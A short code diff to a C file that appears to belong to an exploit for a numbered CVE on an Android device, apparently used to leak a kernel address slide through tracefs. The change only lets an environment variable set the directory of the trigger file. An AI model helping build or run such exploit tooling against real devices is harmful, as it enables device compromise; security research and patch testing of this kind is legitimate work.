@@ -75,8 +75,10 @@ static int slide_tracefs_parse_page(
 }
 
 static int slide_tracefs_trigger(void) {
-  char path[96];
-  snprintf(path, sizeof(path), "/data/local/tmp/.s23-trace-io-%d", getpid());
+  char path[512];
+  const char *base = getenv("CVE43499_TMPDIR");
+  if (!base || base[0] != '/') base = "/data/local/tmp";
+  snprintf(path, sizeof(path), "%s/.s23-trace-io-%d", base, getpid());
   int fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
   if (fd < 0) {
     pr_error("slide tracefs trigger open failed errno=%d\n", errno);
